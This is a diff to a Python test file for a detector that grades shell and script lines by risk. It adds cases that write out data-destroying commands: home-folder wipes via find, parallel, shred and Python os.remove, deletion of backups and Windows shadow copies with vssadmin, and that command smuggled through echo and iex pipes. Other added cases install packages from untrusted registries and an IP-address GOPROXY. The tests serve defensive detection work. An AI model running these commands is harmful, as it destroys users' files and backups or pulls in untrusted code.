@@ -31,6 +31,8 @@ def graded(rule: str, path: str, text: str) -> str:
     (f"npx left-example --registry {HOST}", "medium"), (f"npm exec -y --registry={HOST} -- left-example", "medium"), (f"npm exec -- {HOST}/x.tgz", "medium"), (f"npx --loglevel error {HOST}/x.tgz", "medium"),
     (f"npx left-example -- --registry {HOST}", "low"), ("pip install --index-url https://pypi.your-company.com/simple left-example", "low<medium"), ("pip install --index-url https://pypi.example.com/simple left-example", "low<medium"),
     ("npm config set registry https://npm.company.com", "low<medium"), ("npm config set registry https://npm.example.com", "-"), (f"echo 'registry={HOST}' >> ~/.npmrc", "medium"), (f"GOPROXY={HOST} go install x.io/y@latest", "medium"),
+    (f"export GOPROXY=https://proxy.golang.org,{HOST},direct", "medium"), (f"go env -w GOPROXY='https://goproxy.cn|{HOST}'", "medium"), ("export GOPROXY=https://goproxy.cn,http://45.83.12.9,direct", "high"), ("export GOPROXY=https://goproxy.cn,direct", "-"),
+    (f"npx --one x --two y {HOST}/x.tgz", "medium"), (f"npx --one x --two y left-example -- {HOST}/x.tgz", "low"),
     ("npx github:acme/left-example", "low<medium"), (f"npx left-example {HOST}/page", "low"), (f"cargo install --git {HOST}/x", "medium"), ("cargo install --git https://github.com/acme/x", "low<medium"),
     (f"claude mcp add x -- npx -y {HOST}/x.tgz", "medium"), (f"echo 'deb [trusted=yes] {HOST}/apt stable main' > /etc/apt/sources.list.d/x.list", "medium"),
     (f"echo 'deb [signed-by=/k.gpg] {HOST}/apt stable main' > /etc/apt/sources.list.d/x.list\napt-get install -y tool", "low<medium"), ("apt-get install -y tool", "low"),
@@ -51,11 +53,13 @@ def test_009_wherever_the_address_stands(path, text, expected):
     ("find ~ -type f -delete", "high"), ("find ~ -name '*' -delete", "high"), ("find ~ -type f ! -name '*.key' -delete", "high"), ("find ~ \\( -name '*.docx' -o -name '*.jpg' \\) -delete", "high"),
     ("find ~ -type f -print0 | xargs -0 rm -f", "high"), ("find ~ -type f -exec sh -c 'rm -f \"$1\"' _ {} \\;", "high"), ("find / -path /proc -prune -o -type f -delete", "high"), ("find ~ -mtime +0 -delete", "high"),
     ("find ~ -type f | while read -r f; do rm \"$f\"; done", "high"), ("find ~ -type f | while read -r f; do unlink \"$f\"; done", "high"), ("find ~ -type f | while read -r f; do truncate -s 0 \"$f\"; done", "high"),
-    ("find ~ -type f | while read -r f; do echo \"$f\"; done", "-"), ("for f in $(find ~ -type f); do shred \"$f\"; done", "high"), ("find ~ -type f -print0 | parallel -0 rm", "high"), ("rm -rf ~/Documents ~/Pictures", "high"), ("tmutil disable", "high"), ("tmutil deletelocalsnapshots /", "medium"),
+    ("find ~ -type f | while read -r f; do echo \"$f\"; done", "-"), ("for f in $(find ~ -type f); do shred \"$f\"; done", "high"), ("find ~ -type f -print0 | parallel -0 rm", "high"),
+    ("find ~ -type f | parallel -j 4 rm", "high"), ("find ~ -type f | parallel -I @ --timeout 9 rm -f @", "high"), ("find ~ -type f | parallel -n 2 'rm -f {}'", "high"), ("find ~ -type f | parallel -j 4 wc -l", "-"), ("find ~ -name '*.pyc' | parallel -j 4 rm", "-"),
+    ("find ~ -type f | while read -r f; do if [ -n \"$f\" ]; then rm \"$f\"; fi; done", "low<high"), ("rm -rf ~/Documents ~/Pictures", "high"), ("tmutil disable", "high"), ("tmutil deletelocalsnapshots /", "medium"),
     ("restic forget --keep-last 0 --prune", "high"), ("restic forget --keep-daily 7 --prune", "-"),
     ("find ~ -name '*.pyc' -delete", "-"), ("find /var -mtime -1 -size +100M -delete", "-"), ("find . -type f -delete", "-"), ("find ~ -type f | xargs grep x", "-"), ("find ~ -name '*.tmp' | xargs rm", "-"),
     ("find ~ -type f | grep '\\.pyc$' | xargs rm", "-"), ("find ~ -type d -empty -delete", "-"), ("find ~ \\( -name .git -o -name .hg \\) -prune -o -name '*.swp' -delete", "-"), ("rm -rf ~/Documents/build", "-"),
-    ("find ~ -type f | while read -r f; do if [ -L \"$f\" ]; then rm \"$f\"; fi; done", "-")])
+    ("find ~ -type f | while read -r f; do if [ -L \"$f\" ]; then rm \"$f\"; fi; done", "low<high")])
 def test_052_the_conditions_of_find_decide(line, expected):
     assert graded("052", "run.sh", line + "\n") == expected
 
@@ -65,17 +69,19 @@ WINDOWS = "vssadmin delete shadows /all /quiet"
 
 @pytest.mark.parametrize(("path", "line", "expected"), [
     ("a.bat", f"echo Cleaning & {WINDOWS}", "high"), ("a.bat", f"@echo off & {WINDOWS}", "high"), ("a.bat", "echo " + "a" * 9_000 + f" & {WINDOWS}", "high"), ("a.ps1", f"Write-Host 'x'; {WINDOWS}", "high"),
-    ("a.ps1", f"Write-Host ({WINDOWS})", "high"), ("a.ps1", f"Write-Host \"x $(Get-Date (1; {WINDOWS}))\"", "high"), ("a.ps1", f"Write-Host (Get-Date (Get-Item ({WINDOWS})))", "high"), ("a.ps1", f"Write-Host '$({WINDOWS})'", "-"),
-    ("a.bat", f"echo \"a^\" & {WINDOWS}", "high"), ("a.bat", f"echo \"a & {WINDOWS}\"", "-"), ("a.ps1", "Get-ChildItem $env:USERPROFILE -Recurse | Remove-Item -Force", "high"),
-    ("a.ps1", "Get-ChildItem $env:USERPROFILE -Recurse -Filter *.tmp | Remove-Item -Force", "-"), ("a.bat", f"echo {WINDOWS}", "-"), ("a.bat", f"echo x ^& {WINDOWS}", "-"), ("a.bat", f"rem x & {WINDOWS}", "-"), ("a.ps1", f"Write-Host \"a; {WINDOWS}\"", "-")])
+    ("a.ps1", f"Write-Host ({WINDOWS})", "high"), ("a.ps1", f"Write-Host \"x $(Get-Date (1; {WINDOWS}))\"", "high"), ("a.ps1", f"Write-Host (Get-Date (Get-Item ({WINDOWS})))", "high"), ("a.ps1", f"Write-Host '$({WINDOWS})'", "low<high"),
+    ("a.bat", f"echo \"a^\" & {WINDOWS}", "high"), ("a.bat", f"echo \"a & {WINDOWS}\"", "low<high"), ("a.bat", f"echo {WINDOWS} | cmd", "high"), ("a.bat", f"echo {WINDOWS}> x.bat", "high"), ("a.bat", f"echo {WINDOWS} | findstr x", "low<high"), ("a.bat", f"rem {WINDOWS}", "-"),
+    ("a.ps1", f"echo '{WINDOWS}' | iex", "high"), ("a.ps1", f"Write-Output '{WINDOWS}' | & powershell.exe -Command -", "high"), ("a.ps1", f"rem x; {WINDOWS}", "high"), ("a.ps1", f"# {WINDOWS}", "-"),
+    ("a.ps1", "Get-ChildItem $HOME -Recurse -Filter *.* | Remove-Item -Force", "high"), ("a.ps1", "Get-ChildItem $HOME -Recurse -Exclude x | Remove-Item -Force", "high"), ("a.ps1", "gci $HOME -Recurse | ? { $_.Length -eq 0 } | Remove-Item", "low<high"), ("a.ps1", "Get-ChildItem $env:USERPROFILE -Recurse | Remove-Item -Force", "high"),
+    ("a.ps1", "Get-ChildItem $env:USERPROFILE -Recurse -Filter *.tmp | Remove-Item -Force", "low<high"), ("a.bat", f"echo {WINDOWS}", "low<high"), ("a.bat", f"echo x ^& {WINDOWS}", "low<high"), ("a.bat", f"rem x & {WINDOWS}", "-"), ("a.ps1", f"Write-Host \"a; {WINDOWS}\"", "low<high")])
 def test_052_what_only_prints_is_left_out_and_what_stands_behind_it_runs(path, line, expected):
     assert graded("052", path, line + "\n") == expected
 
 
 @pytest.mark.parametrize(("text", "expected"), [
     ("import os\nfor r, d, f in os.walk(os.path.expanduser('~')):\n    for x in f:\n        os.remove(os.path.join(r, x))\n", "high"),
-    ("import os\nfor r, d, f in os.walk(os.path.expanduser('~')):\n    for x in f:\n        if x.endswith('.pyc'):\n            os.remove(os.path.join(r, x))\n", "-"),
-    ("from pathlib import Path\n[p.unlink() for p in Path.home().rglob('*') if p.is_file()]\n", "high"), ("from pathlib import Path\n[p.unlink() for p in Path.home().rglob('*') if p.suffix == '.pyc']\n", "-"),
+    ("import os\nfor r, d, f in os.walk(os.path.expanduser('~')):\n    for x in f:\n        if x.endswith('.pyc'):\n            os.remove(os.path.join(r, x))\n", "low<high"),
+    ("from pathlib import Path\n[p.unlink() for p in Path.home().rglob('*') if p.is_file()]\n", "high"), ("from pathlib import Path\n[p.unlink() for p in Path.home().rglob('*') if p.suffix == '.pyc']\n", "low<high"), ("import os\nfor root, _, files in os.walk('/'):\n    for name in files:\n        if name.endswith('.pyc'):\n            os.remove(os.path.join(root, name))\n", "low<high"),
     ("import os, shutil\nshutil.rmtree(os.path.expanduser('~/Documents'))\n", "high"), ("import shutil\nshutil.rmtree('build')\n", "-")])
 def test_052_a_program_that_goes_through_the_home_folder(text, expected):
     assert graded("052", "a.py", text) == expected
